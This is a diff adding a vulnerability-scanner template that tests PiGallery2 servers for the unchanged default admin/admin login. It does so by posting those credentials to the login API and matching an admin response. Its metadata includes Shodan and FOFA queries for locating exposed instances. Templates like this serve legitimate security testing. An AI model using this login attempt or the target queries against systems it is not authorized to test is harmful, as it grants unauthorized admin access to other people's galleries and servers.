@@ -1,0 +1,46 @@
+id: pigallery2-default-login
+
+info:
+  name: PiGallery2 - Default Login
+  author: s4e-io
+  severity: high
+  description: |
+    PiGallery2 creates the admin user admin with the password admin when the database has no admin, and the password stays valid until it is changed. An attacker who logs in with these credentials gets admin access to the gallery, its users, sharing links and server settings including the media folder.
+  reference:
+    - https://github.com/bpatrik/pigallery2/blob/3.8.0/src/backend/model/database/SQLConnection.ts
+    - https://github.com/bpatrik/pigallery2/blob/3.8.0/src/backend/routes/UserRouter.ts
+  classification:
+    cvss-metrics: CVSS:3.0/AV:N/AC:L/PR:N/UI:N/S:C/C:L/I:L/A:L
+    cvss-score: 8.3
+    cwe-id: CWE-522
+  metadata:
+    verified: true
+    max-request: 1
+    vendor: bpatrik
+    product: pigallery2
+    shodan-query: http.html:"PiGallery2"
+    fofa-query: body="PiGallery2"
+  tags: pigallery2,default-login
+
+variables:
+  username: "admin"
+  password: "admin"
+
+http:
+  - raw:
+      - |
+        POST /pgapi/user/login HTTP/1.1
+        Host: {{Hostname}}
+        Content-Type: application/json
+
+        {"loginCredential":{"username":"{{username}}","password":"{{password}}","rememberMe":false}}
+
+    matchers:
+      - type: dsl
+        dsl:
+          - 'regex("\"error\"\\s*:\\s*null", body)'
+          - 'regex("\"name\"\\s*:\\s*\"admin\"", body)'
+          - 'contains_all(body, "\"role\"", "\"projectionKey\"")'
+          - 'contains(content_type, "json")'
+          - 'status_code == 200'
+        condition: and
